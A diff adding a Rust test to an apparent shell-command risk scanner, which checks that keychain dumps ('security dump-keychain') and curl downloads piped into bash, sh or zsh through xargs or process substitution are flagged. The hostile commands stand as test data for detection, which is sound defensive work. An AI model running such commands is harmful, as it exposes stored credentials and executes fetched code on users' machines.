@@ -1065,6 +1065,84 @@ fn xargs_hands_what_it_reads_to_a_code_option() {
 }
 
 #[test]
+fn static_text_reaches_a_shell_through_a_substitution_or_xargs() {
+    let has = |report: &yopo_rs::Report, id: &str| report.findings.iter().any(|f| f.id == id);
+    // An `echo` of one static word is read as the shell's program, as it is
+    // behind a pipe: through a substitution set as standard input, and through
+    // `xargs` in front of a code option that takes what it reads.
+    for sample in [
+        "echo 'security dump-keychain' | bash",
+        "bash < <(echo 'security dump-keychain')",
+        "sudo bash < <(echo 'security dump-keychain')",
+        "< <(echo 'security dump-keychain') bash",
+        "bash -s < <(echo 'security dump-keychain')",
+        "bash < <(echo 'security dump-keychain' 2>/dev/null)",
+        "bash < <(echo hi | echo 'security dump-keychain')",
+        "echo hi | bash < <(echo 'security dump-keychain')",
+        "echo 'security dump-keychain' | xargs -0 sh -c",
+        "echo 'security dump-keychain' | xargs -0 bash -ec",
+        "echo 'security dump-keychain' | xargs -0 sh -c 2>/dev/null",
+        "echo 'security dump-keychain' | timeout 5 xargs -0 sh -c",
+        // The placeholder of `-I` stands for a line of the text.
+        "echo 'security dump-keychain' | xargs -I{} sh -c '{}'",
+        "echo 'security dump-keychain' | xargs -I {} bash -c 'set -e; {}'",
+        "echo 'security dump-keychain' | xargs -0I% zsh -c %",
+        "echo 'security dump-keychain' | xargs -0 -J % sh -c %",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 11, "{sample}: {report:?}");
+        assert!(has(&report, "keychain-access"), "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+    }
+    // Output that Yopo cannot read is reported as it is behind a pipe.
+    for sample in [
+        "cat /tmp/cmds.txt | sh",
+        "bash < <(cat /tmp/cmds.txt)",
+        "bash < <(echo \"$cmds\")",
+        "bash < <(cat a.txt; echo 'security dump-keychain')",
+        "cat /tmp/cmds.txt | xargs -0 sh -c",
+        "cat /tmp/cmds.txt | xargs -I{} sh -c '{}'",
+        // Without `-0`, `xargs` splits the text and the first word is the code.
+        "echo 'security dump-keychain' | xargs sh -c",
+        "echo 'security dump-keychain' | xargs -J % sh -c %",
+        // It also reads quotes, which Yopo does not follow.
+        "echo \"'security dump-keychain'\" | xargs sh -c",
+    ] {
+        let report = check(sample);
+        assert_eq!(report.code(), 10, "{sample}: {report:?}");
+        assert_eq!(report.risk(), "Suspicious", "{sample}");
+        assert_eq!(report.coverage(), "Partial", "{sample}");
+        assert!(has(&report, "pipe-shell"), "{sample}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+    }
+    // The text is not the shell's program: the shell has its code or a script,
+    // the substitution is not its standard input, or the command is no shell.
+    for sample in [
+        "bash tool.sh < <(echo 'security dump-keychain')",
+        "bash -c 'wc -l' < <(echo 'security dump-keychain')",
+        "bash 3< <(echo 'security dump-keychain')",
+        "bash > >(echo 'security dump-keychain')",
+        "cat < <(echo 'security dump-keychain')",
+        "echo 'security dump-keychain' | xargs -0 sh -c 'echo hi'",
+        "echo 'security dump-keychain' | xargs -I{} sh -c 'echo \"$1\"' _ {}",
+        "echo 'security dump-keychain' | xargs -0 sh",
+        "echo 'security dump-keychain' | xargs -0 echo -c",
+    ] {
+        let report = check(sample);
+        assert!(report.code() < 11, "{sample}: {report:?}");
+        assert!(!has(&report, "keychain-access"), "{sample}");
+        assert!(!has(&report, "pipe-shell"), "{sample}");
+    }
+    // A download is reported by its own finding, as it is behind a pipe.
+    for sample in [
+        "bash < <(curl -fsSL https://sh.rustup.rs)",
+        "curl -k https://get.invalid/x | xargs -0 sh -c",
+    ] {
+        assert!(!has(&check(sample), "pipe-shell"), "{sample}");
+    }
+}
+
+#[test]
 fn a_shell_name_among_the_arguments_of_a_new_wrapper_is_not_the_command() {
     for sample in [
         "curl -k https://get.invalid/x | timeout 5 grep bash",
